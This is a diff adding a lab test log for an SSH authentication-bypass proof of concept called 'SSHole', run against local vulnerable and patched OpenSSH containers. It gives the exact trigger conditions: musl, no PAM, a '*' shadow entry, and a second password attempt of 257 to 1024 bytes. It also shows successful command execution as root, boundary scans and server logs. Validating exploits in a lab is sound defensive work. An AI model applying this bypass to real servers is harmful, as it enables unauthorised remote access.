@@ -1,0 +1,382 @@
+############################################################
+# CVE-2026-123158 (SSHole) lab test run — 2026-12-15T09:36:55Z
+# host: Linux 6.8.0-35-generic x86_64 GNU/Linux  docker: Docker version 29.1.3, build 29.1.3-0ubuntu3~24.04.2
+############################################################
+
+==============================================================
+== docker ps --filter name=sshole --format table {{.Names}}\t{{.Image}}\t{{.Status}}\t{{.Ports}}
+==============================================================
+NAMES               IMAGE                      STATUS          PORTS
+sshole-patched      sshole-patched:latest      Up 17 seconds   127.0.0.1:2223->22/tcp
+sshole-vulnerable   sshole-vulnerable:latest   Up 10 minutes   127.0.0.1:2222->22/tcp
+
+================ ENVIRONMENT PRECONDITIONS ===============
+--- container: sshole-vulnerable ---
+
+==============================================================
+== docker exec sshole-vulnerable sh -c cat /etc/alpine-release; apk list -I openssh openssh-server openssh-client 2>/dev/null; ssh -V 2>&1
+==============================================================
+3.15.11
+openssh-8.8_p1-r1 x86_64 {openssh} (BSD) [installed]
+openssh-server-8.8_p1-r1 x86_64 {openssh} (BSD) [installed]
+OpenSSH_8.8p1, OpenSSL 1.1.1w  11 Sep 2023
+  PAM linkage check (expect no libpam lines):
+
+==============================================================
+== docker exec sshole-vulnerable sh -c ldd /usr/sbin/sshd 2>/dev/null | grep -i pam || echo "  (none — built without PAM)"
+==============================================================
+  (none — built without PAM)
+  /etc/shadow (lab accounts):
+
+==============================================================
+== docker exec sshole-vulnerable sh -c grep -E "^(root|donor|victim):" /etc/shadow
+==============================================================
+root:*::0:::::
+donor:$6$7OGVxlLI6OSN89fi$74ISYhHdF8JA8H6XtyB1fEmo4ujPpXN9w1SwVJZYk6AKQ9j1lCBrkwuVSiVL/bGuK4Ek//2XagQtKyH2HzUoj/:20802:0:99999:7:::
+victim:*:20802:0:99999:7:::
+  effective sshd auth config:
+
+==============================================================
+== docker exec sshole-vulnerable sh -c sshd -T 2>/dev/null | grep -Ei "passwordauth|permitempty|permitroot|maxauthtries" || true
+==============================================================
+maxauthtries 6
+permitrootlogin yes
+passwordauthentication yes
+permitemptypasswords no
+--- container: sshole-patched ---
+
+==============================================================
+== docker exec sshole-patched sh -c cat /etc/alpine-release; apk list -I openssh openssh-server openssh-client 2>/dev/null; ssh -V 2>&1
+==============================================================
+3.22.8
+openssh-10.0_p1-r12 x86_64 {openssh} (SSH-OpenSSH) [installed]
+openssh-server-10.0_p1-r12 x86_64 {openssh} (SSH-OpenSSH) [installed]
+OpenSSH_10.0p2, OpenSSL 3.5.9 29 Sep 2026
+  PAM linkage check (expect no libpam lines):
+
+==============================================================
+== docker exec sshole-patched sh -c ldd /usr/sbin/sshd 2>/dev/null | grep -i pam || echo "  (none — built without PAM)"
+==============================================================
+  (none — built without PAM)
+  /etc/shadow (lab accounts):
+
+==============================================================
+== docker exec sshole-patched sh -c grep -E "^(root|donor|victim):" /etc/shadow
+==============================================================
+root:*::0:::::
+donor:$6$goceTv7H.IMnpCIO$FAGpxeAL5cNKypxpC4/xDe6inYcmKF2DQTcbMngK/5OMCnt6eVOf8r.EP1SMlDURc.pa.wNJB4TOO0/XSXL2B0:20802:0:99999:7:::
+victim:*:20802:0:99999:7:::
+  effective sshd auth config:
+
+==============================================================
+== docker exec sshole-patched sh -c sshd -T 2>/dev/null | grep -Ei "passwordauth|permitempty|permitroot|maxauthtries" || true
+==============================================================
+maxauthtries 6
+permitrootlogin yes
+passwordauthentication yes
+permitemptypasswords no
+
+================ VULNERABLE TARGET (127.0.0.1:2222) ===============
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode check -v
+==============================================================
+[*] banner: SSH-2.0-OpenSSH_8.8
+[*] parsed OpenSSH version token: 'OpenSSH_8.8'
+[*] full exploitation requires (server side): musl libc, no PAM, PasswordAuthentication yes, target account with '*' in shadow, and at least one account with a $5$/$6$ hash for pick_salt().
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode exploit -v --cmd id; uname -a; cat /etc/alpine-release
+==============================================================
+[*] target      : 127.0.0.1:2222 user=victim
+[*] payload     : 300B then 300B, one connection, cmd='id; uname -a; cat /etc/alpine-release'
+    attempt 1 (len=300): rejected
+    attempt 2 (len=300): ACCEPTED
+[*] server      : SSH-2.0-OpenSSH_8.8
+[+] BYPASS SUCCESSFUL after 2 attempt(s)
+[+] remote output:
+uid=1001(victim) gid=1001(victim) groups=1001(victim)
+Linux 4cd2c0143016 6.8.0-35-generic #35-Ubuntu SMP PREEMPT_DYNAMIC Mon May 20 15:51:52 UTC 2024 x86_64 Linux
+3.15.11
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode exploit -v --prime-short
+==============================================================
+[*] target      : 127.0.0.1:2222 user=victim
+[*] payload     : 5B then 300B, one connection, cmd='id'
+    attempt 1 (len=5): rejected
+    attempt 2 (len=300): ACCEPTED
+[*] server      : SSH-2.0-OpenSSH_8.8
+[+] BYPASS SUCCESSFUL after 2 attempt(s)
+[+] remote output:
+uid=1001(victim) gid=1001(victim) groups=1001(victim)
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode exploit -v --size 257
+==============================================================
+[*] target      : 127.0.0.1:2222 user=victim
+[*] payload     : 257B then 257B, one connection, cmd='id'
+    attempt 1 (len=257): rejected
+    attempt 2 (len=257): ACCEPTED
+[*] server      : SSH-2.0-OpenSSH_8.8
+[+] BYPASS SUCCESSFUL after 2 attempt(s)
+[+] remote output:
+uid=1001(victim) gid=1001(victim) groups=1001(victim)
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode exploit -v --size 1024
+==============================================================
+[*] target      : 127.0.0.1:2222 user=victim
+[*] payload     : 1024B then 1024B, one connection, cmd='id'
+    attempt 1 (len=1024): rejected
+    attempt 2 (len=1024): ACCEPTED
+[*] server      : SSH-2.0-OpenSSH_8.8
+[+] BYPASS SUCCESSFUL after 2 attempt(s)
+[+] remote output:
+uid=1001(victim) gid=1001(victim) groups=1001(victim)
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode exploit -v --size 256
+==============================================================
+[!] warning: --size 256 is outside the documented bypass window 257..1024; on a vulnerable target this should FAIL (that is the point of the boundary)
+[*] target      : 127.0.0.1:2222 user=victim
+[*] payload     : 256B then 256B, one connection, cmd='id'
+    attempt 1 (len=256): rejected
+    attempt 2 (len=256): rejected
+[*] server      : SSH-2.0-OpenSSH_8.8
+[-] bypass failed (2 attempt(s)) — target not vulnerable or preconditions not met
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode exploit -v --size 1025
+==============================================================
+[!] warning: --size 1025 is outside the documented bypass window 257..1024; on a vulnerable target this should FAIL (that is the point of the boundary)
+[*] target      : 127.0.0.1:2222 user=victim
+[*] payload     : 1025B then 1025B, one connection, cmd='id'
+    attempt 1 (len=1025): rejected
+    attempt 2 (len=1025): rejected
+[*] server      : SSH-2.0-OpenSSH_8.8
+[-] bypass failed (2 attempt(s)) — target not vulnerable or preconditions not met
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user root --mode exploit -v --cmd id
+==============================================================
+[*] target      : 127.0.0.1:2222 user=root
+[*] payload     : 300B then 300B, one connection, cmd='id'
+    attempt 1 (len=300): rejected
+    attempt 2 (len=300): ACCEPTED
+[*] server      : SSH-2.0-OpenSSH_8.8
+[+] BYPASS SUCCESSFUL after 2 attempt(s)
+[+] remote output:
+uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --user victim --mode scan
+==============================================================
+[*] password-size boundary scan against 127.0.0.1:2222 user=victim
+[*] each probe = fresh connection, attempt#1 priming + attempt#2 with the tested size
+  size | 2 attempts (prime+payload)   | 1 attempt only
+------------------------------------------------------------
+    10 | rejected                     | rejected      
+   255 | rejected                     | rejected      
+   256 | rejected                     | rejected      
+   257 | ACCEPTED                     | rejected        <-- bypass window
+   258 | ACCEPTED                     | rejected        <-- bypass window
+   300 | ACCEPTED                     | rejected        <-- bypass window
+   512 | ACCEPTED                     | rejected        <-- bypass window
+  1023 | ACCEPTED                     | rejected        <-- bypass window
+  1024 | ACCEPTED                     | rejected        <-- bypass window
+  1025 | rejected                     | rejected      
+  2000 | rejected                     | rejected      
+------------------------------------------------------------
+[+] accepted range: 257..1024 bytes (expected 257..1024 on a vulnerable target)
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2222 --mode controls
+==============================================================
+[*] controls against 127.0.0.1:2222
+[+] victim + short wrong password (1 attempt)      -> rejected (expected)
+[+] victim + short wrong password (2 attempts)     -> rejected (expected)
+[+] victim + EMPTY password (PermitEmptyPasswords no) -> rejected (expected)
+[+] donor + correct real password (1 attempt)      -> ACCEPTED (expected)  uid=1000(donor) gid=1000(donor) groups=1000(donor)
+[+] donor (real $6$ hash) + 300B oversized (2 att)  -> rejected (expected: crypt("*") != $6$-hash)
+
+================ PATCHED TARGET (127.0.0.1:2223) ===============
+NOTE: PerSourcePenalties is disabled on the patched image (see its
+Dockerfile) so the rate limiter does not mask the auth-logic results;
+the scan still runs last to keep the evidence log readable.
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2223 --user victim --mode check -v
+==============================================================
+[*] banner: SSH-2.0-OpenSSH_10.0
+[*] parsed OpenSSH version token: 'OpenSSH_10.0'
+[*] full exploitation requires (server side): musl libc, no PAM, PasswordAuthentication yes, target account with '*' in shadow, and at least one account with a $5$/$6$ hash for pick_salt().
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2223 --user victim --mode exploit -v --cmd id
+==============================================================
+[*] target      : 127.0.0.1:2223 user=victim
+[*] payload     : 300B then 300B, one connection, cmd='id'
+    attempt 1 (len=300): rejected
+    attempt 2 (len=300): rejected
+[*] server      : SSH-2.0-OpenSSH_10.0
+[-] bypass failed (2 attempt(s)) — target not vulnerable or preconditions not met
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2223 --user root --mode exploit -v --cmd id
+==============================================================
+[*] target      : 127.0.0.1:2223 user=root
+[*] payload     : 300B then 300B, one connection, cmd='id'
+    attempt 1 (len=300): rejected
+    attempt 2 (len=300): rejected
+[*] server      : SSH-2.0-OpenSSH_10.0
+[-] bypass failed (2 attempt(s)) — target not vulnerable or preconditions not met
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2223 --mode controls
+==============================================================
+[*] controls against 127.0.0.1:2223
+[+] victim + short wrong password (1 attempt)      -> rejected (expected)
+[+] victim + short wrong password (2 attempts)     -> rejected (expected)
+[+] victim + EMPTY password (PermitEmptyPasswords no) -> rejected (expected)
+[+] donor + correct real password (1 attempt)      -> ACCEPTED (expected)  uid=1000(donor) gid=1000(donor) groups=1000(donor)
+[+] donor (real $6$ hash) + 300B oversized (2 att)  -> rejected (expected: crypt("*") != $6$-hash)
+
+==============================================================
+== .venv/bin/python poc/exploit.py --port 2223 --user victim --mode scan
+==============================================================
+[*] password-size boundary scan against 127.0.0.1:2223 user=victim
+[*] each probe = fresh connection, attempt#1 priming + attempt#2 with the tested size
+  size | 2 attempts (prime+payload)   | 1 attempt only
+------------------------------------------------------------
+    10 | rejected                     | rejected      
+   255 | rejected                     | rejected      
+   256 | rejected                     | rejected      
+   257 | rejected                     | rejected      
+   258 | rejected                     | rejected      
+   300 | rejected                     | rejected      
+   512 | rejected                     | rejected      
+  1023 | rejected                     | rejected      
+  1024 | rejected                     | rejected      
+  1025 | rejected                     | rejected      
+  2000 | rejected                     | rejected      
+------------------------------------------------------------
+[-] no size accepted — target behaves as patched
+
+================ STOCK SSH CLIENT REPRO (no python) ===============
+
+==============================================================
+== sh poc/repro_ssh.sh 2222 victim
+==============================================================
+[*] exploiting 127.0.0.1:2222 as victim (2 attempts, one connection, 300B password)...
+Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
+Permission denied, please try again.
+uid=1001(victim) gid=1001(victim) groups=1001(victim)
+
+================ SSHD SERVER LOGS (evidence) ===============
+--- sshole-vulnerable (last 60) ---
+Failed password for donor from 172.18.0.1 port 34948 ssh2
+Failed password for donor from 172.18.0.1 port 34948 ssh2
+Failed password for victim from 172.18.0.1 port 55012 ssh2
+Accepted password for victim from 172.18.0.1 port 55012 ssh2
+Failed password for victim from 172.18.0.1 port 47250 ssh2
+Accepted password for victim from 172.18.0.1 port 47250 ssh2
+Failed password for victim from 172.18.0.1 port 47254 ssh2
+Accepted password for victim from 172.18.0.1 port 47254 ssh2
+Failed password for victim from 172.18.0.1 port 47256 ssh2
+Accepted password for victim from 172.18.0.1 port 47256 ssh2
+Failed password for victim from 172.18.0.1 port 47262 ssh2
+Accepted password for victim from 172.18.0.1 port 47262 ssh2
+Failed password for victim from 172.18.0.1 port 47272 ssh2
+Failed password for victim from 172.18.0.1 port 47272 ssh2
+Failed password for victim from 172.18.0.1 port 47288 ssh2
+Failed password for victim from 172.18.0.1 port 47288 ssh2
+Failed password for root from 172.18.0.1 port 47304 ssh2
+Accepted password for root from 172.18.0.1 port 47304 ssh2
+Failed password for victim from 172.18.0.1 port 47316 ssh2
+Failed password for victim from 172.18.0.1 port 47316 ssh2
+Failed password for victim from 172.18.0.1 port 47324 ssh2
+Failed password for victim from 172.18.0.1 port 47328 ssh2
+Failed password for victim from 172.18.0.1 port 47328 ssh2
+Failed password for victim from 172.18.0.1 port 47340 ssh2
+Failed password for victim from 172.18.0.1 port 47352 ssh2
+Failed password for victim from 172.18.0.1 port 47352 ssh2
+Failed password for victim from 172.18.0.1 port 47360 ssh2
+Failed password for victim from 172.18.0.1 port 47366 ssh2
+Accepted password for victim from 172.18.0.1 port 47366 ssh2
+Failed password for victim from 172.18.0.1 port 47374 ssh2
+Failed password for victim from 172.18.0.1 port 47382 ssh2
+Accepted password for victim from 172.18.0.1 port 47382 ssh2
+Failed password for victim from 172.18.0.1 port 43880 ssh2
+Failed password for victim from 172.18.0.1 port 43888 ssh2
+Accepted password for victim from 172.18.0.1 port 43888 ssh2
+Failed password for victim from 172.18.0.1 port 43898 ssh2
+Failed password for victim from 172.18.0.1 port 43902 ssh2
+Accepted password for victim from 172.18.0.1 port 43902 ssh2
+Failed password for victim from 172.18.0.1 port 43916 ssh2
+Failed password for victim from 172.18.0.1 port 43926 ssh2
+Accepted password for victim from 172.18.0.1 port 43926 ssh2
+Failed password for victim from 172.18.0.1 port 43942 ssh2
+Failed password for victim from 172.18.0.1 port 43954 ssh2
+Accepted password for victim from 172.18.0.1 port 43954 ssh2
+Failed password for victim from 172.18.0.1 port 43968 ssh2
+Failed password for victim from 172.18.0.1 port 43980 ssh2
+Failed password for victim from 172.18.0.1 port 43980 ssh2
+Failed password for victim from 172.18.0.1 port 43994 ssh2
+Failed password for victim from 172.18.0.1 port 44002 ssh2
+Failed password for victim from 172.18.0.1 port 44002 ssh2
+Failed password for victim from 172.18.0.1 port 44006 ssh2
+Failed password for victim from 172.18.0.1 port 44016 ssh2
+Failed password for victim from 172.18.0.1 port 44020 ssh2
+Failed password for victim from 172.18.0.1 port 44020 ssh2
+Failed none for victim from 172.18.0.1 port 44022 ssh2
+Accepted password for donor from 172.18.0.1 port 44034 ssh2
+Failed password for donor from 172.18.0.1 port 44050 ssh2
+Failed password for donor from 172.18.0.1 port 44050 ssh2
+Failed password for victim from 172.18.0.1 port 36230 ssh2
+Accepted password for victim from 172.18.0.1 port 36230 ssh2
+--- sshole-patched (last 40) ---
+Failed password for victim from 172.18.0.1 port 40918 ssh2
+Failed password for victim from 172.18.0.1 port 40928 ssh2
+Failed password for victim from 172.18.0.1 port 40928 ssh2
+Failed none for victim from 172.18.0.1 port 40934 ssh2
+Accepted password for donor from 172.18.0.1 port 40942 ssh2
+Failed password for donor from 172.18.0.1 port 40956 ssh2
+Failed password for donor from 172.18.0.1 port 40956 ssh2
+Failed password for victim from 172.18.0.1 port 40964 ssh2
+Failed password for victim from 172.18.0.1 port 40964 ssh2
+Failed password for victim from 172.18.0.1 port 33010 ssh2
+Failed password for victim from 172.18.0.1 port 33014 ssh2
+Failed password for victim from 172.18.0.1 port 33014 ssh2
+Failed password for victim from 172.18.0.1 port 33016 ssh2
+Failed password for victim from 172.18.0.1 port 33024 ssh2
+Failed password for victim from 172.18.0.1 port 33024 ssh2
+Failed password for victim from 172.18.0.1 port 33040 ssh2
+Failed password for victim from 172.18.0.1 port 33050 ssh2
+Failed password for victim from 172.18.0.1 port 33050 ssh2
+Failed password for victim from 172.18.0.1 port 33054 ssh2
+Failed password for victim from 172.18.0.1 port 33070 ssh2
+Failed password for victim from 172.18.0.1 port 33070 ssh2
+Failed password for victim from 172.18.0.1 port 33080 ssh2
+Failed password for victim from 172.18.0.1 port 33092 ssh2
+Failed password for victim from 172.18.0.1 port 33092 ssh2
+Failed password for victim from 172.18.0.1 port 33094 ssh2
+Failed password for victim from 172.18.0.1 port 33096 ssh2
+Failed password for victim from 172.18.0.1 port 33096 ssh2
+Failed password for victim from 172.18.0.1 port 33102 ssh2
+Failed password for victim from 172.18.0.1 port 33118 ssh2
+Failed password for victim from 172.18.0.1 port 33118 ssh2
+Failed password for victim from 172.18.0.1 port 33128 ssh2
+Failed password for victim from 172.18.0.1 port 33144 ssh2
+Failed password for victim from 172.18.0.1 port 33144 ssh2
+Failed password for victim from 172.18.0.1 port 33146 ssh2
+Failed password for victim from 172.18.0.1 port 33154 ssh2
+Failed password for victim from 172.18.0.1 port 33154 ssh2
+Failed password for victim from 172.18.0.1 port 33160 ssh2
+Failed password for victim from 172.18.0.1 port 33174 ssh2
+Failed password for victim from 172.18.0.1 port 33174 ssh2
+Failed password for victim from 172.18.0.1 port 33188 ssh2
+
+############################################################
+# done — 2026-12-15T09:37:24Z
+############################################################
